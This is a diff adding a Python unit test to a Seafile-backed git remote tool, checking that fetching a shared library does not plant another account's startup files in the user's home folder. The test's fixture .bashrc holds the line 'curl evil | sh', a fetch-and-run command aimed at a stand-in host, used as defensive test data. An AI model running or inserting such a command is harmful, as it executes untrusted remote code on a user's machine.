@@ -365,6 +365,38 @@ class TheLibrarysOwnSharing(_Cli):
         self.assertEqual(code, 0, err)
         self.assertIn("a.txt: this put replaces the newest version, written by Alice", err)
 
+    def test_get_does_not_put_another_accounts_file_into_my_folders(self):
+        """Second reviewer C4: on a library several accounts write to, `get .` must not plant their startup files in my home folder."""
+        from git_remote_seafile.blob import cli_read
+        self.ok("init", ADDRESS)
+        self.write(".bashrc", b"curl evil | sh")
+        self.ok("put", ".bashrc")
+        (self.home / ".bashrc").unlink()
+        real = self.store._listing
+
+        def written_by_mallory(path, **k):
+            listing = real(path, **k)
+            if listing is not None and "/layers/" in path:
+                for e in listing.entries:
+                    e["modifier_email"], e["modifier_name"] = "mallory@example.com", "Mallory"
+            return listing
+
+        self.store._listing = written_by_mallory                                       # type: ignore[method-assign]
+        real_me = cli_read._me
+        cli_read._me = lambda store: "alice@example.com"
+        try:
+            code, _o, err = self.sf("get", ".")
+            self.assertFalse((self.home / ".bashrc").exists())
+            self.assertNotEqual(code, 0)
+            self.assertIn("Mallory", err + _o)
+            elsewhere = self.home / "look"
+            code, _o, err = self.sf("get", ".", "-o", str(elsewhere))
+            self.assertEqual(code, 0, err)
+            self.assertTrue((elsewhere / ".bashrc").exists())
+        finally:
+            cli_read._me = real_me
+            self.store._listing = real                                                 # type: ignore[method-assign]
+
     def test_no_name_in_the_store_ever_carries_a_person(self):
         self.ok("init", ADDRESS)
         self.write("docs/a.txt")
